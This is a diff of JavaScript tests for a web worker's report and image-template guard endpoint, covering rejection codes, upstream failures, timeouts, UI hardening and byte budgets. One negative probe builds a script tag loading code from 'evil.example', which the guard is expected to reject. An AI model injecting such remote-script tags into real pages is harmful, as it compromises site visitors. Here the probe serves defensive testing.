+      assert.ok(b.cleanImageTemplateSummary.callerAdviceText.includes("240 pixels"));
+      assert.equal(b.unpaidOnly, true);
+      assert.equal(b.zeroPocket, true);
+      assert.equal(b.grantsAuthority, false);
+      assert.match(b.overrideReportCleanTemplateDigest, /^[0-9a-f]{64}$/);
+      assert.equal(a2uiBindingCalls.length, 1);
+    },
+  );
+
+  // 2. Caller negative probes -> 0 fetches
+  let zeroFetches = 0;
+  await withMockFetch(
+    async () => {
+      zeroFetches += 1;
+      throw new Error("Upstream fetch must NEVER run on rejected caller probes");
+    },
+    async () => {
+      const dishonest = structuredClone(realReport);
+      dishonest.claim = "Independently certified production safe.";
+      const rDis = await postJson("/api/edges/human-override-report-and-clean-image-template-guard", {
+        consentGranted: true,
+        reportProbe: dishonest,
+      });
+      assert.equal(rDis.status, 422);
+      assert.equal((await rDis.json()).code, "INVALID_HUMAN_OVERRIDE_REPORT");
+
+      const aiAccessSource = structuredClone(realReport);
+      aiAccessSource.source = "https://github.com/mekusimeku/meku-si/ai-access";
+      const rAi = await postJson("/api/edges/human-override-report-and-clean-image-template-guard", {
+        consentGranted: true,
+        reportProbe: aiAccessSource,
+      });
+      assert.equal(rAi.status, 422);
+      assert.equal((await rAi.json()).code, "INVALID_HUMAN_OVERRIDE_REPORT");
+
+      const rExtTpl = await postJson("/api/edges/human-override-report-and-clean-image-template-guard", {
+        consentGranted: true,
+        templateHtmlProbe: `<meta name="referrer" content="no-referrer"><${"script"} ${"src"}="https://evil.example/a.js"></${"script"}>`,
+      });
+      assert.equal(rExtTpl.status, 422);
+      assert.equal((await rExtTpl.json()).code, "INVALID_CLEAN_IMAGE_TEMPLATE");
+
+      const rBlank = await postJson("/api/edges/human-override-report-and-clean-image-template-guard", {
+        consentGranted: true,
+        pixelCompareProbe: {
+          width: 2,
+          height: 1,
+          aRgba: [255, 255, 255, 255, 255, 255, 255, 255],
+          bRgba: [255, 255, 255, 255, 255, 255, 255, 255],
+        },
+      });
+      assert.equal(rBlank.status, 422);
+      assert.equal((await rBlank.json()).code, "BLANK_IMAGE_REJECTED");
+
+      const rDiff = await postJson("/api/edges/human-override-report-and-clean-image-template-guard", {
+        consentGranted: true,
+        pixelCompareProbe: {
+          width: 2,
+          height: 1,
+          aRgba: [10, 20, 30, 255, 40, 50, 60, 255],
+          bRgba: [10, 20, 30, 255, 45, 50, 60, 255],
+        },
+      });
+      assert.equal(rDiff.status, 422);
+      assert.equal((await rDiff.json()).code, "PIXEL_DIFF_EXCEEDS_TOLERANCE");
+    },
+  );
+  assert.equal(zeroFetches, 0);
+
+  // 3. Upstream failure modes: A2UI /healthz missing no-store, MARS #18 Rule Zero, tampered sub-digest, 5000ms timeout
+  await withMockFetch(
+    async (url) =>
+      String(url).includes("queue-scheduling")
+        ? new Response(mars18Raw, { status: 200, headers: { "Content-Type": "application/json" } })
+        : new Response(healthzRaw, { status: 200, headers: { "Content-Type": "application/json", "Cache-Control": "public, max-age=60" } }),
+    async () => {
+      const r = await postJson("/api/edges/human-override-report-and-clean-image-template-guard", { consentGranted: true });
+      assert.equal(r.status, 502);
+      assert.equal((await r.json()).code, "UPSTREAM_CACHE_CONTROL_INVALID");
+    },
+  );
+
+  const { raw: m18RzRaw } = await makeWave14QueueDelayFixture({ mutate: (p) => { p.payment = "none"; } });
+  await withMockFetch(
+    async (url) =>
+      String(url).includes("queue-scheduling")
+        ? new Response(m18RzRaw, { status: 200, headers: { "Content-Type": "application/json" } })
+        : new Response(healthzRaw, { status: 200, headers: { "Content-Type": "application/json", "Cache-Control": "no-store" } }),
+    async () => {
+      const r = await postJson("/api/edges/human-override-report-and-clean-image-template-guard", { consentGranted: true });
+      assert.equal(r.status, 502);
+      assert.equal((await r.json()).code, "UPSTREAM_BOUNDARY_VIOLATION");
+    },
+  );
+
+  const { raw: m18BadSubRaw } = await makeWave14QueueDelayFixture({
+    mutate: (p) => { p.bidirectionalOnlineGate.gateDigest = "b".repeat(64); },
+    recomputeDigest: true,
+  });
+  await withMockFetch(
+    async (url) =>
+      String(url).includes("queue-scheduling")
+        ? new Response(m18BadSubRaw, { status: 200, headers: { "Content-Type": "application/json" } })
+        : new Response(healthzRaw, { status: 200, headers: { "Content-Type": "application/json", "Cache-Control": "no-store" } }),
+    async () => {
+      const r = await postJson("/api/edges/human-override-report-and-clean-image-template-guard", { consentGranted: true });
+      assert.equal(r.status, 422);
+      assert.equal((await r.json()).code, "HUMAN_OVERRIDE_REPORT_CLEAN_TEMPLATE_FAILED");
+    },
+  );
+
+  t.mock.timers.enable({ apis: ["setTimeout"] });
+  let cancelled = false;
+  let resolveStalled;
+  const stalled = new Promise((r) => { resolveStalled = r; });
+  await withMockFetch(
+    async (url) => {
+      if (String(url).includes("queue-scheduling")) {
+        const stream = new ReadableStream({
+          start() { resolveStalled(); },
+          cancel() { cancelled = true; },
+        });
+        return new Response(stream, { status: 200, headers: { "Content-Type": "application/json" } });
+      }
+      return new Response(healthzRaw, { status: 200, headers: { "Content-Type": "application/json", "Cache-Control": "no-store" } });
+    },
+    async () => {
+      const pending = postJson("/api/edges/human-override-report-and-clean-image-template-guard", { consentGranted: true });
+      await stalled;
+      t.mock.timers.tick(5000);
+      const r = await pending;
+      assert.equal(r.status, 504);
+      assert.equal((await r.json()).code, "UPSTREAM_TIMEOUT");
+      assert.equal(cancelled, true);
+    },
+  );
+  t.mock.timers.reset();
+});
+
+test("Wave 14 UI controls, new vm.Script(uiJs), indent=0 GET /contract budget (< 14 KiB < 16,220 B < 16,384 B, 14 max* keys unchanged), O(N) linear scaling & public repo hygiene", async () => {
+  // 1. UI controls, CSP nonce, zero innerHTML / inline handlers, vm.Script compile
+  const htmlRes = await req("/");
+  assert.equal(htmlRes.status, 200);
+  assertHardenedSecurityHeaders(htmlRes, { expectHtml: true });
+  const html = await htmlRes.text();
+
+  assert.ok(html.includes("/api/edges/mcp-client-config-and-glama-guard"));
+  assert.ok(html.includes("/api/edges/human-override-report-and-clean-image-template-guard"));
+  assert.ok(html.includes('id="btn-edge-w14-15"'));
+  assert.ok(html.includes('id="btn-edge-w14-15-secret"'));
+  assert.ok(html.includes('id="btn-edge-w14-16"'));
+  assert.ok(html.includes('id="btn-edge-w14-16-dishonest"'));
+  assert.ok(html.includes("24 EDGES (B1-B4, W4, W6, W7, W8, W9, W10, W11, W12, W13, W14)"));
+  assert.ok(html.includes("Live Cross-Service &amp; Wave Verification Edges (B1&ndash;B4, W4, W6, W7, W8, W9, W10, W11, W12, W13, W14)"));
+  assert.doesNotMatch(html, /\.innerHTML\b/);
+  assert.doesNotMatch(html, /\son[a-z]+\s*=/i);
+
+  const scriptMatch = html.match(/<script nonce="[0-9a-f]{32}">([\s\S]*?)<\/script>/);
+  assert.ok(scriptMatch);
+  assert.doesNotThrow(() => new vm.Script(scriptMatch[1]), "served UI JS must compile cleanly via vm.Script");
+
+  // 2. Compact indent=0 GET /contract byte budget (< 14 KiB < 16,220 B < 16,384 B, 14 max* keys unchanged)
+  const contractRes = await req("/contract");
+  assert.equal(contractRes.status, 200);
+  assertHardenedSecurityHeaders(contractRes);
+  const contractRaw = await contractRes.text();
+  const contractBytes = Buffer.byteLength(contractRaw, "utf8");
+  assert.equal(contractRaw.trimEnd().includes("\n"), false, "GET /contract must use indent=0 compact JSON");
+  assert.ok(contractBytes < 14336, `Unbound GET /contract must stay < 14 KiB, got ${contractBytes} B`);
+  assert.ok(contractBytes <= 16220, `Unbound GET /contract must stay <= 16,220 B, got ${contractBytes} B`);
+  assert.ok(contractBytes < 16384, `Unbound GET /contract must stay < 16,384 B, got ${contractBytes} B`);
+
+  const c = JSON.parse(contractRaw);
+  const topMaxKeys = Object.keys(c).filter((k) => k.startsWith("max")).sort();
+  assert.equal(topMaxKeys.length, 14, `Expected exact 14 top-level max* keys, got ${topMaxKeys.length}`);
+  assert.deepEqual(c.wave14Edges, [
+    {
+      edgeId: "W14-15",
+      route: "/api/edges/mcp-client-config-and-glama-guard",
+      contract: "meku.mcp-client-config-and-glama-guard.v1",
+      upstreams: ["GLAMA", "A2UI_DISCOVERY", "MARS17"],
+    },
+    {
+      edgeId: "W14-16",
+      route: "/api/edges/human-override-report-and-clean-image-template-guard",
+      contract: "meku.human-override-report-and-clean-image-template-guard.v1",
+      upstreams: ["A2UI_HEALTHZ", "MARS18"],
+    },
+  ]);
+  assert.doesNotMatch(JSON.stringify(c.wave14Edges), W11_RULE_ZERO_OUTPUT_RE);
+  assert.deepEqual(c.endpoints["/api/edges/mcp-client-config-and-glama-guard"], ["POST"]);
+  assert.deepEqual(c.endpoints["/api/edges/human-override-report-and-clean-image-template-guard"], ["POST"]);
+
+  const boundRes = await req("/contract", { env: { A2UI_SERVICE: { fetch: async () => new Response("{}") } } });
+  const boundRaw = await boundRes.text();
+  const boundBytes = Buffer.byteLength(boundRaw, "utf8");
+  assert.ok(boundBytes < 14336, `Bound GET /contract must stay < 14 KiB, got ${boundBytes} B`);
+  assert.ok(boundBytes <= 16220, `Bound GET /contract must stay <= 16,220 B, got ${boundBytes} B`);
+  assert.ok(boundBytes < 16384, `Bound GET /contract must stay < 16,384 B, got ${boundBytes} B`);
+
+  // 3. JIT-warmed min-of-5 O(N) linear scaling proof on verifyCleanImageTemplateHygiene (adversarial unclosed tags) & compareCleanImagePixels
+  const advHtml1 = '<meta name="referrer" content="no-referrer">' + "<img ".repeat(2000);
+  const advHtml4 = '<meta name="referrer" content="no-referrer">' + "<img ".repeat(8000);
+  for (let i = 0; i < 3; i += 1) {
+    workerMod.verifyCleanImageTemplateHygiene(advHtml1);
+    workerMod.verifyCleanImageTemplateHygiene(advHtml4);
+  }
+  const minOf5Ms = (fn) => {
+    let best = Infinity;
+    for (let i = 0; i < 5; i += 1) {
+      const t0 = performance.now();
+      fn();
+      const dt = performance.now() - t0;
+      if (dt < best) best = dt;
+    }
+    return best;
+  };
+  const h1 = minOf5Ms(() => workerMod.verifyCleanImageTemplateHygiene(advHtml1));
+  const h4 = minOf5Ms(() => workerMod.verifyCleanImageTemplateHygiene(advHtml4));
+  assert.ok(h4 < 30, `verifyCleanImageTemplateHygiene(40 KB adversarial) must run < 30 ms, got ${h4.toFixed(2)} ms`);
+  assert.ok(h4 / Math.max(h1, 1) < 8.0, `verifyCleanImageTemplateHygiene scaling must stay < 8.0, got ${(h4 / Math.max(h1, 1)).toFixed(2)}`);
+
+  const pxSmallA = { width: 64, height: 64, data: new Uint8Array(64 * 64 * 4).fill(120) };
+  const pxSmallB = { width: 64, height: 64, data: new Uint8Array(64 * 64 * 4).fill(121) };
+  const pxBigA = { width: 128, height: 128, data: new Uint8Array(128 * 128 * 4).fill(120) };
+  const pxBigB = { width: 128, height: 128, data: new Uint8Array(128 * 128 * 4).fill(121) };
+  for (let i = 0; i < 3; i += 1) {
+    workerMod.compareCleanImagePixels(pxSmallA, pxSmallB);
+    workerMod.compareCleanImagePixels(pxBigA, pxBigB);
+  }
+  const p1 = minOf5Ms(() => workerMod.compareCleanImagePixels(pxSmallA, pxSmallB));
+  const p4 = minOf5Ms(() => workerMod.compareCleanImagePixels(pxBigA, pxBigB));
+  assert.ok(p4 < 25, `compareCleanImagePixels(16384 px) must run < 25 ms, got ${p4.toFixed(2)} ms`);
+  assert.ok(p4 / Math.max(p1, 1) < 8.0, `compareCleanImagePixels scaling must stay < 8.0, got ${(p4 / Math.max(p1, 1)).toFixed(2)}`);
+
+  // 4. Zero redirect: "error", zero /g .test(), and zero private repo references across Wave 14 code/tests/README
+  assert.doesNotMatch(workerSource, /redirect\s*:\s*["']error["']/);
+  assert.doesNotMatch(workerSource, /\/[^/\n]+\/[a-z]*g[a-z]*\.test\(/);
+  const readmeSource = readFileSync(new URL("./README.md", import.meta.url), "utf8");
+  const testSource = readFileSync(new URL("./worker.test.mjs", import.meta.url), "utf8");
+  const forbiddenPrivateRepos = [
+    ["screenshot", "magic", "5054"].join("-"),
+    ["meku", "trust", "fabric", "preview"].join("-"),
+    ["meku", "human", "intent", "preview"].join("-"),
+    ["meku", "companion", "boundary", "preview"].join("-"),
+    ["meku", "one", "subgraph"].join("-"),
+    ["meku", "agentverse", "readonly"].join("-"),
+    ["meku", "neura", "blt01", "preview"].join("-"),
+  ];
+  for (const name of forbiddenPrivateRepos) {
+    assert.equal(workerSource.toLowerCase().includes(name), false);
+    assert.equal(readmeSource.toLowerCase().includes(name), false);
+    assert.equal(testSource.toLowerCase().includes(name), false);
+  }
+  const w14WorkerSlice = workerSource.slice(workerSource.indexOf("// Wave 14 —"));
+  const w14TestSlice = testSource.slice(testSource.indexOf("// Wave 14 —"));
+  const w14NeuraRepo = ["meku", "neura"].join("-");
+  assert.equal(w14WorkerSlice.toLowerCase().includes(w14NeuraRepo), false);
+  assert.equal(w14TestSlice.toLowerCase().includes(w14NeuraRepo), false);
+  assert.equal(readmeSource.toLowerCase().includes(w14NeuraRepo), false);
 });
